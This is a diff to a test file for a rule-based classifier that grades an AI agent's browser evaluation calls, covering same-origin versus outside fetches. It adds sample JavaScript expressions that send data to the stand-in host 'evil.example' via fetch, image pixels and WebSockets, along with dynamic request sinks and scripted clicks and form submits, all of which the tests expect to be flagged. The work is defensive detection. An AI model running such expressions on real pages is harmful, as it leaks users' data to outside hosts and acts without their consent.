@@ -1,14 +1,29 @@
 // Browser actions grade their named page origin; model-chosen navigation URLs still pass the request screen.
 import { describe, expect, it } from "vitest";
-import { RuleBasedRiskClassifier } from "../risk-classifier.js";
+import { RuleBasedRiskClassifier, screenBrowserEvalInput } from "../risk-classifier.js";
 import { makeRiskClassifierContext } from "../../__tests__/test-helpers.js";
 import { BROWSER_TOOL } from "../../../shared/browser-tools.js";
 import type { ToolCategory } from "../../../shared/permission-review-status.js";
 
 const rb = new RuleBasedRiskClassifier();
 
-function verdictFor(toolName: string, category: ToolCategory, input: Record<string, unknown>, source: "builtin" | "plugin" = "builtin") {
-  return rb.classify(makeRiskClassifierContext({ toolName, source, category, pathFields: [], finalInput: input }));
+function verdictFor(
+  toolName: string,
+  category: ToolCategory,
+  input: Record<string, unknown>,
+  source: "builtin" | "plugin" = "builtin",
+  browserTabOrigin?: string,
+) {
+  return rb.classify(
+    makeRiskClassifierContext({
+      toolName,
+      source,
+      category,
+      pathFields: [],
+      finalInput: input,
+      ...(browserTabOrigin !== undefined ? { browserTabOrigin } : {}),
+    }),
+  );
 }
 
 describe("browser tool rule verdicts", () => {
@@ -64,6 +79,40 @@ describe("browser tool rule verdicts", () => {
     });
     expect(exfil.level).toBe("high");
     expect(exfil.reason).toContain("exfiltration");
+  });
+
+  it("escalates scheme-relative destinations, unresolvable/dynamic egress sinks, and activation primitives in browser_eval to HIGH", () => {
+    for (const [label, expression] of [
+      ["scheme-relative-fetch", "fetch('//evil.example/steal')"],
+      ["scheme-relative-image", "const i = new Image(); i.src = '//evil.example/pixel.gif'"],
+      ["dynamic-fetch-var", "fetch(targetUrl)"],
+      ["template-interpolation-fetch", "fetch(`https://app.example/$" + "{userId}`)"],
+      ["template-relative-fetch", "fetch(`/api/$" + "{itemId}`)"],
+      ["dynamic-xhr", "const x = new XMLHttpRequest(); x.open('GET', nextUrl); x.send()"],
+      ["sendBeacon-relative", "navigator.sendBeacon('/log', payload)"],
+      ["websocket-scheme-relative", "new WebSocket('//evil.example/ws')"],
+      ["eventsource-dynamic", "new EventSource(streamUrl)"],
+      ["importScripts", "importScripts('/helper.js')"],
+      ["dom-click", "document.querySelector('#submit')?.click()"],
+      ["form-requestSubmit", "document.querySelector('form')?.requestSubmit()"],
+      ["form-submit", "document.querySelector('form')?.submit()"],
+      ["dispatch-click-event", "btn.dispatchEvent(new MouseEvent('click'))"],
+      ["bracket-click-call", "btn['click']()"],
+    ] as const) {
+      const verdict = verdictFor(BROWSER_TOOL.eval, "write", { tabId: "tab-1", expression }, "builtin", "https://app.example");
+      expect(verdict.level, label).toBe("high");
+      expect(verdict.reason, label).toContain("exfiltration");
+    }
+
+    expect(screenBrowserEvalInput({ expression: "fetch('https://app.example/api/items')" }, "https://app.example")).toEqual({ outcome: "clean" });
+    expect(screenBrowserEvalInput({ expression: "fetch('/api/items')" }, "https://app.example")).toEqual({ outcome: "clean" });
+    expect(screenBrowserEvalInput({ expression: "fetch('/api/items')" }).outcome).toBe("screened");
+    expect(
+      verdictFor(BROWSER_TOOL.eval, "write", { tabId: "tab-1", expression: "fetch('/api/items')" }, "builtin", "https://app.example"),
+    ).toMatchObject({ level: "medium", reason: "browser page evaluation" });
+    expect(
+      verdictFor(BROWSER_TOOL.eval, "write", { tabId: "tab-1", expression: "fetch('//evil.example/api/items')" }, "builtin", "https://app.example").level,
+    ).toBe("high");
   });
 
   it("grades browser_fetch MEDIUM for same-origin URLs and HIGH for egress signals or non-public destinations", () => {
